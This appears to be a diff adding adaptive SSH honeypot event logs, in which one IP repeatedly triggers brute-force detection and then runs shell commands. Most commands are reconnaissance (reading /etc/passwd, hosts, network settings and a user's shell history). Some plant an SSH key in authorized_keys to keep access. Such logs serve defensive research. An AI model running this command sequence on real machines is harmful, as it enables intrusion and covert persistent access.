+{"ts": "2026-12-19T18:32:16.346810+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-19T18:32:19.053067+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "getent group"}
+{"ts": "2026-12-19T18:32:40.996091+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:32:40.996299+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:32:40.996355+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:32:43.701097+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:32:46.707013+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:32:49.412656+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_NAME /etc/os-release"}
+{"ts": "2026-12-19T18:32:51.818381+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:32:54.524135+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:32:56.928003+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/motd"}
+{"ts": "2026-12-19T18:32:59.634170+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-19T18:33:02.039230+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id -a"}
+{"ts": "2026-12-19T18:33:04.745556+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "groups"}
+{"ts": "2026-12-19T18:33:07.151004+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /home"}
+{"ts": "2026-12-19T18:33:09.857106+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cd /home/phil"}
+{"ts": "2026-12-19T18:33:12.261705+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l"}
+{"ts": "2026-12-19T18:33:34.207675+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:33:34.207994+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:33:34.208090+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:33:36.914561+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:33:39.619327+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:33:42.324171+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_NAME /etc/os-release"}
+{"ts": "2026-12-19T18:33:44.729169+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:33:47.435298+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:33:50.141143+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/motd"}
+{"ts": "2026-12-19T18:33:52.546895+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/passwd"}
+{"ts": "2026-12-19T18:33:55.252294+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep root /etc/passwd"}
+{"ts": "2026-12-19T18:33:57.958232+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id -a"}
+{"ts": "2026-12-19T18:34:00.362707+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /home"}
+{"ts": "2026-12-19T18:34:03.069532+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /home/phil/ssh/authorized_keys"}
+{"ts": "2026-12-19T18:34:05.475008+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir /home/phil/.ssh"}
+{"ts": "2026-12-19T18:34:27.420773+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:34:27.420977+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:34:27.421036+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:34:30.127583+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:34:32.531817+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:34:35.538921+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_NAME /etc/os-release"}
+{"ts": "2026-12-19T18:34:37.943850+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:34:40.347737+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:34:43.053996+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/motd"}
+{"ts": "2026-12-19T18:34:45.458257+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/passwd"}
+{"ts": "2026-12-19T18:34:48.465365+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep root /etc/passwd"}
+{"ts": "2026-12-19T18:34:50.871366+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id -a"}
+{"ts": "2026-12-19T18:34:53.576938+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /home"}
+{"ts": "2026-12-19T18:34:55.982692+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /home/phil/ssh/authorized_keys"}
+{"ts": "2026-12-19T18:34:58.688019+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir /home/phil/.ssh"}
+{"ts": "2026-12-19T18:35:21.233225+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:35:21.233395+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:35:21.233476+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:35:23.938168+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:35:26.343161+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:35:29.049865+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hostname"}
+{"ts": "2026-12-19T18:35:31.454553+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:35:33.858677+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:35:36.566127+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-19T18:35:39.272837+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id -a"}
+{"ts": "2026-12-19T18:35:41.978408+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home"}
+{"ts": "2026-12-19T18:35:44.683607+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil"}
+{"ts": "2026-12-19T18:35:47.089585+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /home/phil/.bash_history"}
+{"ts": "2026-12-19T18:35:49.793726+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir /home/phil/.ssh"}
+{"ts": "2026-12-19T18:35:52.499147+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "touch /home/phil/.ssh/authorized_keys"}
+{"ts": "2026-12-19T18:36:14.445780+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:36:14.446043+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:36:14.446096+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:36:17.151712+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:36:19.557033+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:36:22.263289+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESC /etc/os-release"}
+{"ts": "2026-12-19T18:36:24.668597+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep ID_LIKE"}
+{"ts": "2026-12-19T18:36:27.374727+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep CODENAME"}
+{"ts": "2026-12-19T18:36:29.779244+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep VERSION_ID"}
+{"ts": "2026-12-19T18:36:32.484880+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep VERSION"}
+{"ts": "2026-12-19T18:36:35.190366+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep ARCH"}
+{"ts": "2026-12-19T18:36:37.895652+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "lsb_release -a"}
+{"ts": "2026-12-19T18:36:40.300978+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt show linux-image-amd64"}
+{"ts": "2026-12-19T18:36:43.007336+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt update"}
+{"ts": "2026-12-19T18:36:45.412324+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt list --upgradable"}
+{"ts": "2026-12-19T18:37:07.360800+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:37:07.361041+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:37:07.361117+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:37:10.067379+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:37:12.773729+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:37:15.178813+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESCRIPTION /etc/os-release"}
+{"ts": "2026-12-19T18:37:17.883432+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hostname"}
+{"ts": "2026-12-19T18:37:20.288616+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:37:22.694133+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:37:25.400095+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/network/interfaces"}
+{"ts": "2026-12-19T18:37:28.106353+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/sysconfig/networking"}
+{"ts": "2026-12-19T18:37:30.512146+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:37:33.218586+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ip addr show"}
+{"ts": "2026-12-19T18:37:35.925102+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/resolv.conf"}
+{"ts": "2026-12-19T18:37:38.329633+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/resolv.conf"}
+{"ts": "2026-12-19T18:38:00.577807+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:38:00.578161+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:38:00.578205+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:38:03.285535+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:38:05.691285+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:38:08.398924+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_NAME /etc/os-release"}
+{"ts": "2026-12-19T18:38:10.804498+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-19T18:38:13.510626+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep phil /etc/passwd"}
+{"ts": "2026-12-19T18:38:16.215632+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil"}
+{"ts": "2026-12-19T18:38:18.920954+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil/.*"}
+{"ts": "2026-12-19T18:38:21.325307+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir /home/phil/.ssh"}
+{"ts": "2026-12-19T18:38:24.031382+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "touch /home/phil/.ssh/authorized_keys"}
+{"ts": "2026-12-19T18:38:26.738683+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '' > /home/phil/.ssh/authorized_keys"}
+{"ts": "2026-12-19T18:38:29.745418+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "chmod 700 /home/phil/.ssh"}
+{"ts": "2026-12-19T18:38:52.291743+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:38:52.292168+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:38:52.292255+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:38:55.298291+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:38:57.703301+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:39:00.411162+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESCRIPTION /etc/os-release"}
+{"ts": "2026-12-19T18:39:02.816117+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hostname"}
+{"ts": "2026-12-19T18:39:05.222359+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:39:07.928807+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:39:10.634098+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/network/interfaces"}
+{"ts": "2026-12-19T18:39:13.040843+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/sysconfig/networking"}
+{"ts": "2026-12-19T18:39:15.747961+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:39:18.153111+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAS /etc/hosts"}
+{"ts": "2026-12-19T18:39:20.858887+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ip addr show"}
+{"ts": "2026-12-19T18:39:23.264081+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/resolv.conf"}
+{"ts": "2026-12-19T18:39:45.207344+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:39:45.207560+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:39:45.207652+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:39:47.913549+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:39:50.620415+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:39:53.024453+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESCRIPTION /etc/os-release"}
+{"ts": "2026-12-19T18:39:55.730327+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep ID_LIKE"}
+{"ts": "2026-12-19T18:39:58.436233+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep VERSION_ID"}
+{"ts": "2026-12-19T18:40:00.840430+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep CODENAME"}
+{"ts": "2026-12-19T18:40:03.546686+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep VERSION"}
+{"ts": "2026-12-19T18:40:05.952663+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "lsb_release -a"}
+{"ts": "2026-12-19T18:40:08.659494+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt show ubuntu"}
+{"ts": "2026-12-19T18:40:11.065500+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt --purge cache"}
+{"ts": "2026-12-19T18:40:13.772309+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "apt-key list"}
+{"ts": "2026-12-19T18:40:16.177144+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "dpkg --list | grep linux-image"}
+{"ts": "2026-12-19T18:40:38.118875+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:40:38.119103+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:40:38.119183+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:40:41.125717+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:40:43.831798+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:40:46.537974+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_ID /etc/os-release"}
+{"ts": "2026-12-19T18:40:49.545789+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo $DESKTOP_ENVIRONMENT_ID"}
+{"ts": "2026-12-19T18:40:52.251320+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/xdg/autostart*"}
+{"ts": "2026-12-19T18:40:54.656322+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /home"}
+{"ts": "2026-12-19T18:40:57.361757+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil"}
+{"ts": "2026-12-19T18:40:59.766531+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil/.bash_history"}
+{"ts": "2026-12-19T18:41:02.473040+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -l /home/phil"}
+{"ts": "2026-12-19T18:41:05.179570+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p ~/.ssh"}
+{"ts": "2026-12-19T18:41:07.885457+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "touch ~/.ssh/authorized_keys"}
+{"ts": "2026-12-19T18:41:10.589704+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC...' > ~/.ssh/a"}
+{"ts": "2026-12-19T18:41:32.533280+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-19T18:41:32.533480+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:41:32.533538+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:41:35.239412+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:41:37.644691+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:41:40.350243+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_NAME /etc/os-release"}
+{"ts": "2026-12-19T18:41:42.755172+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:41:45.460674+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
+{"ts": "2026-12-19T18:41:48.166690+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/motd"}
+{"ts": "2026-12-19T18:41:50.572019+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/passwd"}
+{"ts": "2026-12-19T18:41:53.278063+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep root /etc/passwd"}
+{"ts": "2026-12-19T18:41:55.682815+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id -a"}
+{"ts": "2026-12-19T18:41:58.387703+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /home"}
+{"ts": "2026-12-19T18:42:01.094450+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /home/phil/ssh/authorized_keys"}
+{"ts": "2026-12-19T18:42:03.498745+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir /home/phil/.ssh"}
+{"ts": "2026-12-19T18:42:25.446460+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:42:25.446930+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:42:25.446994+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:42:28.152736+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:42:30.858978+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:42:33.564150+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release | grep DESKTOP_ENVIRONMENT_ID"}
+{"ts": "2026-12-19T18:42:35.969045+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo $DESKTOP_ENVIRONMENT_ID"}
+{"ts": "2026-12-19T18:42:38.675714+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo $XDG_SESSION_TYPE"}
+{"ts": "2026-12-19T18:42:41.080162+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/X11/Xsession"}
+{"ts": "2026-12-19T18:42:43.785464+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /usr/lib/xorg"}
+{"ts": "2026-12-19T18:42:46.492485+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/xdg/autostart"}
+{"ts": "2026-12-19T18:42:49.197894+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/xdg/DisplayManager-*"}
+{"ts": "2026-12-19T18:42:51.602279+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/xdg/Session*"}
+{"ts": "2026-12-19T18:42:54.608201+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls /etc/xdg/DisplayManager"}
+{"ts": "2026-12-19T18:42:57.014282+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/motd"}
+{"ts": "2026-12-19T18:43:18.958246+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-19T18:43:18.958458+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-19T18:43:18.958535+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-19T18:43:21.663270+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/os-release"}
+{"ts": "2026-12-19T18:43:24.370718+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAME /etc/os-release"}
+{"ts": "2026-12-19T18:43:26.776391+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep DESKTOP_ENVIRONMENT_ID /etc/os-release"}
+{"ts": "2026-12-19T18:43:29.783205+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep ID_LIKE /etc/os-release"}
+{"ts": "2026-12-19T18:43:32.188173+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/hosts"}
+{"ts": "2026-12-19T18:43:34.893878+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "grep NAS3 /etc/hosts"}
+{"ts": "2026-12-19T18:43:37.299994+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "hostname -f"}
